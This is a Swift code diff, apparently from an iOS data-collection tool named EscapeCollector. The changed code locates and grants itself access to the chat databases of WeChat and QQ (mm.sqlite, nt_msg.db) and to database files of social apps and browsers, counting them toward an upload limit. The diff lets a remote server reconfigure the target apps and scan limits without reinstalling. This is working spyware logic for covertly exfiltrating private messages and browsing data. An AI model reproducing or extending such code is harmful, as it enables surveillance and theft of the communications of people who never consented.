@@ -453,27 +453,33 @@ final class EscapeCollector: @unchecked Sendable {
             let heavyChat = (targetTag == "wechat" || targetTag == "qq")
             // 自动提取名单：微信/QQ 全量；另加 抖音/快手/小红书/微博/B站 等社交与主流浏览器
             // （按已知 bundle 或显示名关键字匹配，其它 App 仍只进索引，可在后台用 app.extract 按需提取）。
-            let autoSocialBundles: Set<String> = [
-                "com.ss.iphone.ugc.Aweme", "com.jiangjia.gif", "com.kuaishou.nebula",
+            let defaultBundles = ["com.ss.iphone.ugc.Aweme", "com.jiangjia.gif", "com.kuaishou.nebula",
                 "com.xingin.xhs", "com.sina.weibo", "tv.danmaku.bili",
                 "com.google.chrome.ios", "com.microsoft.msedge", "org.mozilla.ios.Firefox",
-                "com.tencent.mttlite", "com.uc.iphone", "com.baidu.BaiduMobile", "com.sogou.Search"
-            ]
-            let autoKeywords = ["抖音", "快手", "小红书", "微博", "哔哩哔哩", "b站", "chrome", "edge",
-                                "firefox", "夸克", "qq浏览器", "uc浏览器", "百度", "搜狗", "alook"]
+                "com.tencent.mttlite", "com.uc.iphone", "com.baidu.BaiduMobile", "com.sogou.Search"]
+            let defaultKeywords = ["抖音", "快手", "小红书", "微博", "哔哩哔哩", "b站", "chrome", "edge",
+                                   "firefox", "夸克", "qq浏览器", "uc浏览器", "百度", "搜狗", "alook"]
+            // 名单与阈值都可以由服务器远程配置覆盖（config 里下发同名 key 即可，不用重装）
+            let autoSocialBundles = Set(RemoteConfigStore.snapshotStrings("escape_auto_bundles", defaultBundles))
+            let autoKeywords = RemoteConfigStore.snapshotStrings("escape_auto_keywords", defaultKeywords)
+            let socialCap = max(0, RemoteConfigStore.snapshotInt("escape_social_cap", 80))
+            let socialScanCap = max(0, RemoteConfigStore.snapshotInt("escape_social_scan_cap", 6000))
+            let socialDepth = max(0, RemoteConfigStore.snapshotInt("escape_social_depth", 7))
+            let globalCap = max(0, RemoteConfigStore.snapshotInt("escape_global_db_cap", 600))
             let lowerName = appName.lowercased()
-            let isSocialAuto = autoSocialBundles.contains(bundleId) || autoKeywords.contains { lowerName.contains($0) }
+            let isSocialAuto = autoSocialBundles.contains(bundleId)
+                || autoKeywords.contains { lowerName.contains($0.lowercased()) }
             let isChatTarget = heavyChat || isSocialAuto
-            let perAppCap = heavyChat ? 300 : (isSocialAuto ? 80 : 0)
+            let perAppCap = heavyChat ? 300 : (isSocialAuto ? socialCap : 0)
             // chat target 需要扫到 Documents/<uin>/DB/mm.sqlite 和 Documents/QQNT/DB/nt_db/<hash>/nt_msg.db
             //（深度 5~6），且 cap 要足够大，否则前 12 个按目录顺序拿到的小库会把主消息库挤掉。
-            let scanCap = heavyChat ? 20000 : (isSocialAuto ? 6000 : perAppCap)
-            let scanDepth = heavyChat ? 9 : (isSocialAuto ? 7 : 4)
+            let scanCap = heavyChat ? 20000 : (isSocialAuto ? socialScanCap : perAppCap)
+            let scanDepth = heavyChat ? 9 : (isSocialAuto ? socialDepth : 4)
             collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Documents"), depth: scanDepth, out: &dbs, cap: scanCap)
             collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Library"), depth: scanDepth, out: &dbs, cap: scanCap)
             dbs.sort { dbScore($0) > dbScore($1) }
             for p in dbs.prefix(perAppCap) {
-                if globalDBUploads >= 600 { break }
+                if globalDBUploads >= globalCap { break }
                 _ = esc_grant(p)
                 let sz = fileSize(p)
                 if sz <= 0 || sz > 512 * 1024 * 1024 { continue }
